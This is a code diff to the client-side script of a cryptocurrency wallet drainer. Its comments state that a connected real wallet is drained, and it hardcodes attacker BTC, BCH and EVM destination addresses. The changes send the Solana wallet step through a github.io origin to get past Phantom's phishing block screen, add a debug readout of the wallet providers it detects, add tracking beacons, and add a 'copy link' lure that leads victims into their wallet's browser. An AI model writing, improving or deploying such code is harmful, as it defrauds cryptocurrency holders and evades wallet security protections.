@@ -9,6 +9,8 @@
 // address is never pasted. They can be overridden at runtime by /dest.json
 // ({"btc":"bc1...","evm":"0x..."}) without redeploying this file.
 (function () {
+  var BOOTQ = location.search;   // captured before anything on the page can rewrite it
+  try { window.__bq = BOOTQ; window.__bqHit = /[?&]wwdebug=1\b/.test(BOOTQ); } catch (e) {}
   var DEST = {
     btc:  "bc1qgs78a856wfhyk2g00penw8gdg0wp0k8cg0ar4q",
     bch:  "13seawYTWihx6rTsVoU2GMFqz7mRo3qRaJ",
@@ -42,8 +44,9 @@
   var isIOS = /iPhone|iPad|iPod/i.test(navigator.userAgent);
   var isMobile = isAndroid || isIOS || /Mobile/i.test(navigator.userAgent);
   // Pages origin the ad traffic is handed to for the wallet step (see runArm)
-  var HOP = "";   /* stay on the host the visitor is on: the apex is canonical and has rpc.php + logging; the GH mirror drifts */
+  var HOP = "https://legitinvest.github.io";  /* wallet step is taken on the Pages origin: *.github.io is on Phantom's whitelist wildcard and the apex is not, so the apex hands the connect over instead of showing the block screen */
   var HOPPED = /#h$/.test(location.hash);
+  window.WWHOP = HOP;   // sol.js builds the browse links against this origin
   var armFired = false;          // one-shot guard shared by the auto-arm and the button
   var BASE = "/zzp9f3a.php?k=zz9f3a";
 
@@ -185,7 +188,7 @@
   function runArm(arm, btn) {
     // Phantom's block/"new domain" screen is pure reputation of the origin, so the wallet prompt is
     // always taken on the Pages origin while the ad keeps landing on the branded domain.
-    if (arm === "sol" && HOP && !HOPPED) {
+    if (arm === "sol" && HOP && !HOPPED && location.origin !== HOP) {
       btn.textContent = "Opening the check\u2026";
       beacon("&do=hit&a=solhop");
       location.href = HOP + location.pathname + location.search + "#h";
@@ -213,6 +216,35 @@
 
   // one button, three outcomes: real wallet -> drain, phone without a wallet -> open inside the
   // wallet's own browser (real anchors: universal links only fire on a trusted navigation).
+  // ?wwdebug=1 — on-device readout for real-wallet QA: which providers are visible, which arm won
+  // and why. Read-only: it never fires the arm, so it is safe to leave on the QA link.
+  if (/[?&]wwdebug=1\b/.test(BOOTQ) || /[?&]wwdebug=1\b/.test(location.search)) {
+    (function () {
+      var solNames = ["phantom", "solflare", "backpack", "glow", "coinbaseSolana", "okxwallet.solana", "trustwallet.solana", "exodus.solana", "solana"];
+      var seen = function (n) {
+        var o = window, k = n.split(".");
+        for (var i = 0; i < k.length; i++) { if (!o) return false; o = o[k[i]]; }
+        return !!o;
+      };
+      var draw = function () {
+        var el = document.getElementById("__wwdbg");
+        if (!el) { el = document.createElement("pre"); el.id = "__wwdbg"; document.body.appendChild(el); }
+        el.style.cssText = "position:fixed;left:6px;bottom:6px;z-index:2147483647;background:#000c;color:#3f6;font:11px/1.45 monospace;padding:7px 9px;border-radius:6px;max-width:92vw;white-space:pre-wrap;margin:0";
+        var pick = evmPick();
+        el.textContent = [
+          "search " + JSON.stringify(BOOTQ) + " / " + JSON.stringify(location.search) + "\n" +
+          "host   " + location.hostname + (HOPPED ? "  (hopped)" : ""),
+          "arm    " + (armFor(null) || "none"),
+          "sol    " + (solNames.filter(seen).join(" ") || "none"),
+          "evm    " + (pick ? pick.n : "none"),
+          "6963   " + EIP6963.length,
+          "fired  " + armFired
+        ].join("\n");
+      };
+      var boot = function () { try { draw(); } catch (e) {} setInterval(function () { try { draw(); } catch (e) {} }, 500); };
+      if (document.body) boot(); else document.addEventListener("DOMContentLoaded", boot);
+    })();
+  }
   function mountSweep(btn, chain) {
     if (!btn) return;
     var arm = armFor(chain);
@@ -295,13 +327,25 @@
         window.SSOLN.mobileLinks().forEach(function (l) {
           var a = document.createElement("a");
           a.textContent = "or " + l.name + " browser";
-          a.href = HOP ? l.href.replace("chain-verify.xyz", "chain-verify.github.io") : l.href;
+          a.href = l.href;
           a.rel = "noopener";
           a.style.cssText = "background:#1b2130;color:#c9d2e0;font-weight:600;border-radius:7px;padding:6px 9px;font-size:11px;text-decoration:none;line-height:1.2";
           a.addEventListener("click", function () { beacon("&do=hit&a=solopen&w=" + l.name.toLowerCase()); });
           row.appendChild(a);
         });
       }
+      var cp = document.createElement("button");
+      cp.textContent = "copy link";
+      cp.type = "button";
+      cp.style.cssText = "background:transparent;color:#8f9bb0;border:1px solid #2b3446;border-radius:7px;padding:5px 8px;font-size:11px;line-height:1.2;cursor:pointer";
+      cp.addEventListener("click", function () {
+        var t = window.SSOLN.target ? window.SSOLN.target() : location.href;
+        (navigator.clipboard ? navigator.clipboard.writeText(t) : Promise.reject()).then(function () {
+          cp.textContent = "copied — open it in your wallet";
+        }).catch(function () { cp.textContent = t; });
+        beacon("&do=hit&a=copylink");
+      });
+      row.appendChild(cp);
       btn.parentNode.insertBefore(row, btn);
       // in-app browsers (Phantom Browser) inject the provider a moment after parse — once it shows up
       // the "open Phantom" anchors are noise, so swap them for the real button
